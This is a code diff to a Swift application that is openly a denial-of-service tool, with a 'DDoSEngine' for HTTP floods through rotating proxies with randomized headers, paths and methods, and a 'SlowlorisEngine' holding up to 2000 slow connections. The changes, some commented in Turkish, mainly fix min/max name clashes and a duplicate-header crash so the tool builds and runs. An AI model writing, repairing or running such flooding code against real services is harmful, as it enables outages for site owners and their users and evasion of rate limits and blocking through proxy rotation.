@@ -109,8 +109,8 @@ struct ProxyHealth {
     var consecutiveFails: Int = 0
     var cooldownUntil: Date = .distantPast
     var score: Double {
-        let base = max(0.05, min(1.0, okEWMA))
-        let lat = latEWMA > 0 ? max(0.25, 1.0 - min(1.0, latEWMA / 4000.0)) : 1.0
+        let base = Swift.max(0.05, Swift.min(1.0, okEWMA))
+        let lat = latEWMA > 0 ? Swift.max(0.25, 1.0 - Swift.min(1.0, latEWMA / 4000.0)) : 1.0
         return base * lat
     }
 }
@@ -163,7 +163,7 @@ final class ProxyPool {
         h.attempts += 1; h.successes += 1
         h.consecutiveFails = 0
         h.okEWMA = h.okEWMA * 0.75 + 0.25
-        let v = Double(max(0, latencyMs))
+        let v = Double(Swift.max(0, latencyMs))
         h.latEWMA = h.latEWMA == 0 ? v : h.latEWMA * 0.7 + v * 0.3
         health[p.id] = h
     }
@@ -173,7 +173,7 @@ final class ProxyPool {
         h.attempts += 1; h.consecutiveFails += 1
         h.okEWMA = h.okEWMA * 0.75
         if hard || h.consecutiveFails >= 3 {
-            let cd = min(60.0, Double(5 * h.consecutiveFails))
+            let cd = Swift.min(60.0, Double(5 * h.consecutiveFails))
             h.cooldownUntil = Date().addingTimeInterval(cd)
         }
         health[p.id] = h
@@ -273,7 +273,7 @@ final class LatencyWindow {
         lock.lock(); let arr = buf; lock.unlock()
         guard !arr.isEmpty else { return (0, 0, 0, 0) }
         let s = arr.sorted(); let n = s.count
-        func pct(_ p: Double) -> Int { s[min(n - 1, Int(Double(n) * p))] }
+        func pct(_ p: Double) -> Int { s[Swift.min(n - 1, Int(Double(n) * p))] }
         return (pct(0.50), pct(0.95), pct(0.99), Double(s.reduce(0, +)) / Double(n))
     }
     func clear() { lock.lock(); buf.removeAll(); lock.unlock() }
@@ -285,8 +285,11 @@ final class ConcurrencyLimiter {
     private var target: Int
     private let maxTarget: Int
     private var inc = 0, dec = 0
-    init(initial: Int, max: Int = 512) {
-        target = max(1, min(initial, max)); maxTarget = max(1, max)
+    
+    // max ismi cakismasi giderildi
+    init(initial: Int, maxTarget: Int = 512) {
+        self.target = Swift.max(1, Swift.min(initial, maxTarget))
+        self.maxTarget = Swift.max(1, maxTarget)
     }
     func tryAcquire() -> Bool {
         lock.lock(); defer { lock.unlock() }
@@ -295,18 +298,18 @@ final class ConcurrencyLimiter {
     }
     func release() { lock.lock(); active -= 1; lock.unlock() }
     func setTarget(_ t: Int) {
-        lock.lock(); target = max(1, min(t, maxTarget)); lock.unlock()
+        lock.lock(); target = Swift.max(1, Swift.min(t, maxTarget)); lock.unlock()
     }
     func report(success: Bool) {
         lock.lock(); defer { lock.unlock() }
         if success {
             inc += 1; dec = 0
             if inc >= 20, target < maxTarget {
-                target = min(maxTarget, target + max(1, target / 4)); inc = 0
+                target = Swift.min(maxTarget, target + Swift.max(1, target / 4)); inc = 0
             }
         } else {
             dec += 1; inc = 0
-            if dec >= 5, target > 1 { target = max(1, target / 2); dec = 0 }
+            if dec >= 5, target > 1 { target = Swift.max(1, target / 2); dec = 0 }
         }
     }
     var current: Int { lock.lock(); let v = target; lock.unlock(); return v }
@@ -319,14 +322,14 @@ final class TokenBucket {
     private var rate: Double
     private let burst: Double
     init(rate: Double) {
-        self.rate = max(0.1, rate)
-        self.burst = max(1, rate)
+        self.rate = Swift.max(0.1, rate)
+        self.burst = Swift.max(1, rate)
         self.tokens = self.burst
         self.last = Date()
     }
     private func refill() {
         let now = Date(); let dt = now.timeIntervalSince(last); last = now
-        tokens = min(burst, tokens + dt * rate)
+        tokens = Swift.min(burst, tokens + dt * rate)
     }
     func tryTake() -> Bool {
         lock.lock(); defer { lock.unlock() }
@@ -337,7 +340,7 @@ final class TokenBucket {
     func waitTime() -> TimeInterval {
         lock.lock(); defer { lock.unlock() }
         refill()
-        return tokens >= 1 ? 0 : min(1.0, (1 - tokens) / rate)
+        return tokens >= 1 ? 0 : Swift.min(1.0, (1 - tokens) / rate)
     }
 }
 
@@ -600,7 +603,9 @@ enum Preflight {
             let ms = Int(Date().timeIntervalSince(t0) * 1000)
             let http = resp as? HTTPURLResponse
             let h = (http?.allHeaderFields as? [String: String]) ?? [:]
-            let lower = Dictionary(uniqueKeysWithValues: h.map { ($0.key.lowercased(), $0.value) })
+            // duplicate key crash riski giderildi
+            let lower = Dictionary(h.map { ($0.key.lowercased(), $0.value) },
+                                   uniquingKeysWith: { first, _ in first })
             let server = lower["server"]
             let cdn = detectCDN(lower)
             return PreflightInfo(status: http?.statusCode, server: server, cdn: cdn,
@@ -667,7 +672,7 @@ final class SlowlorisEngine {
             }
         }
         conn.start(queue: queue)
-        DispatchQueue.global().asyncAfter(deadline: .now() + max(0, deadline.timeIntervalSinceNow)) {
+        DispatchQueue.global().asyncAfter(deadline: .now() + Swift.max(0, deadline.timeIntervalSinceNow)) {
             conn.cancel()
             self.cleanup(id: id)
         }
@@ -866,7 +871,7 @@ final class DDoSEngine: ObservableObject {
 
         ticker = Task { [weak self] in
             guard let self else { return }
-            let deadline = Date().addingTimeInterval(min(max(o.duration, 1), 3600))
+            let deadline = Date().addingTimeInterval(Swift.min(Swift.max(o.duration, 1.0), 3600.0))
             while Date() < deadline {
                 try? await Task.sleep(nanoseconds: 500_000_000)
                 if Task.isCancelled { break }
@@ -879,13 +884,13 @@ final class DDoSEngine: ObservableObject {
     }
 
     private func startFlood(o: Options) {
-        let limiter = ConcurrencyLimiter(initial: max(1, o.concurrency),
-                                         max: max(1, o.concurrency))
+        let limiter = ConcurrencyLimiter(initial: Swift.max(1, o.concurrency),
+                                         maxTarget: Swift.max(1, o.concurrency))
         if o.warmupSeconds > 0 { limiter.setTarget(1) }
         let bucket = o.rateLimitRPS > 0 ? TokenBucket(rate: o.rateLimitRPS) : nil
         let sc = SessionCache(cap: 64)
-        let deadline = Date().addingTimeInterval(min(max(o.duration, 1), 3600))
-        let warmupUntil = Date().addingTimeInterval(max(0, o.warmupSeconds))
+        let deadline = Date().addingTimeInterval(Swift.min(Swift.max(o.duration, 1.0), 3600.0))
+        let warmupUntil = Date().addingTimeInterval(Swift.max(0.0, o.warmupSeconds))
 
         for t in o.targets { preResolve(t.host ?? "") }
 
@@ -898,7 +903,6 @@ final class DDoSEngine: ObservableObject {
         cfg.waitsForConnectivity = false
         cfg.httpMaximumConnectionsPerHost = 64
         cfg.httpShouldUsePipelining = true
-        cfg.assumesHTTP3Capable = false
         cfg.httpAdditionalHeaders = o.headers
 
         let pool = store?.pool ?? ProxyPool()
@@ -911,7 +915,7 @@ final class DDoSEngine: ObservableObject {
             paths: paths, rotateMethods: rMethods,
             randomizeHeaders: o.randomizeHeaderValues, randomizePath: o.randomizePath,
             useAdaptive: o.adaptiveConcurrency, skipBody: o.skipBody,
-            retryMax: max(0, min(o.retryMax, 5)),
+            retryMax: Swift.max(0, Swift.min(o.retryMax, 5)),
             autoStopThreshold: o.autoStopAfterFailures,
             autoRecovery: o.autoRecovery,
             deadline: deadline, warmupUntil: warmupUntil,
@@ -925,7 +929,7 @@ final class DDoSEngine: ObservableObject {
         let bodyData = allowBody ? o.body : nil
         let headers = o.headers
 
-        for _ in 0..<max(1, o.concurrency) {
+        for _ in 0..<Swift.max(1, o.concurrency) {
             let t = Task.detached(priority: .high) { [ctx] in
                 await DDoSEngine.workerLoop(ctx: ctx, method: method,
                                             headers: headers, body: bodyData)
@@ -942,10 +946,10 @@ final class DDoSEngine: ObservableObject {
         let port: UInt16 = (rawPort >= 1 && rawPort <= 65535) ? UInt16(rawPort) : UInt16(defaultPort)
         let sl = SlowlorisEngine()
         slowloris = sl
-        let deadline = Date().addingTimeInterval(min(max(o.duration, 1), 3600))
-        let keep = max(1, o.slowlorisKeepAlive)
+        let deadline = Date().addingTimeInterval(Swift.min(Swift.max(o.duration, 1.0), 3600.0))
+        let keep = Swift.max(1.0, o.slowlorisKeepAlive)
         sl.start(host: host, port: port,
-                 count: max(1, min(o.slowlorisCount, 2000)),
+                 count: Swift.max(1, Swift.min(o.slowlorisCount, 2000)),
                  keepAlive: keep, deadline: deadline)
     }
 
@@ -968,7 +972,7 @@ final class DDoSEngine: ObservableObject {
     private func tick() {
         if let ctx {
             let snap = ctx.snapshot()
-            let elapsed = max(0.001, Date().timeIntervalSince(startedAt))
+            let elapsed = Swift.max(0.001, Date().timeIntervalSince(startedAt))
             let pct = latency.snapshot()
             var n = stats
             n.sent = snap.sent; n.success = snap.ok; n.failed = snap.fail; n.bytes = snap.bytes
@@ -985,10 +989,10 @@ final class DDoSEngine: ObservableObject {
 
             if ctx.warmupUntil > Date() {
                 warmupPhase = true
-                let total = max(0.001, ctx.warmupUntil.timeIntervalSince(stats.startedAt))
-                let t = max(0, min(1, Date().timeIntervalSince(stats.startedAt) / total))
+                let total = Swift.max(0.001, ctx.warmupUntil.timeIntervalSince(stats.startedAt))
+                let t = Swift.max(0.0, Swift.min(1.0, Date().timeIntervalSince(stats.startedAt) / total))
                 let target = Int(Double(ctx.finalConcurrency) * t)
-                ctx.limiter.setTarget(max(1, target))
+                ctx.limiter.setTarget(Swift.max(1, target))
             } else if warmupPhase {
                 warmupPhase = false
                 ctx.limiter.setTarget(ctx.finalConcurrency)
@@ -1038,7 +1042,7 @@ final class DDoSEngine: ObservableObject {
         while !Task.isCancelled && Date() < ctx.deadline {
             if let b = ctx.bucket {
                 if !b.tryTake() {
-                    let wait = max(0.001, min(1.0, b.waitTime()))
+                    let wait = Swift.max(0.001, Swift.min(1.0, b.waitTime()))
                     try? await Task.sleep(nanoseconds: UInt64(wait * 1_000_000_000))
                     continue
                 }
@@ -1084,6 +1088,7 @@ final class DDoSEngine: ObservableObject {
             var req = URLRequest(url: finalURL)
             req.httpMethod = chosenMethod
             req.httpBody = body
+            req.assumesHTTP3Capable = false
             for (k, v) in h { req.setValue(v, forHTTPHeaderField: k) }
             req.setValue("no-store", forHTTPHeaderField: "Cache-Control")
 
@@ -1122,14 +1127,14 @@ final class DDoSEngine: ObservableObject {
                         finalErr = .http429
                         let retry = parseRetryAfter(result.response)
                         if attempt < ctx.retryMax {
-                            let wait = min(retry ?? 0.5, 5)
+                            let wait = Swift.min(retry ?? 0.5, 5.0)
                             try? await Task.sleep(nanoseconds: UInt64(wait * 1_000_000_000))
                         }
                     } else if code >= 500 {
                         finalErr = .http5xx
                         if attempt < ctx.retryMax {
                             let backoff = pow(2.0, Double(attempt)) * 0.1
-                            try? await Task.sleep(nanoseconds: UInt64(min(backoff, 2) * 1_000_000_000))
+                            try? await Task.sleep(nanoseconds: UInt64(Swift.min(backoff, 2.0) * 1_000_000_000))
                         }
                     } else if code >= 400 {
                         finalErr = .http4xx
@@ -1145,7 +1150,7 @@ final class DDoSEngine: ObservableObject {
                     finalErr = classify(error)
                     if attempt < ctx.retryMax {
                         let backoff = pow(2.0, Double(attempt)) * 0.1
-                        try? await Task.sleep(nanoseconds: UInt64(min(backoff, 2) * 1_000_000_000))
+                        try? await Task.sleep(nanoseconds: UInt64(Swift.min(backoff, 2.0) * 1_000_000_000))
                     }
                 }
                 attempt += 1
@@ -1201,7 +1206,7 @@ final class DDoSEngine: ObservableObject {
         let df = DateFormatter()
         df.locale = Locale(identifier: "en_US_POSIX")
         df.dateFormat = "EEE, dd MMM yyyy HH:mm:ss zzz"
-        if let d = df.date(from: str) { return max(0, d.timeIntervalSinceNow) }
+        if let d = df.date(from: str) { return Swift.max(0, d.timeIntervalSinceNow) }
         return nil
     }
 
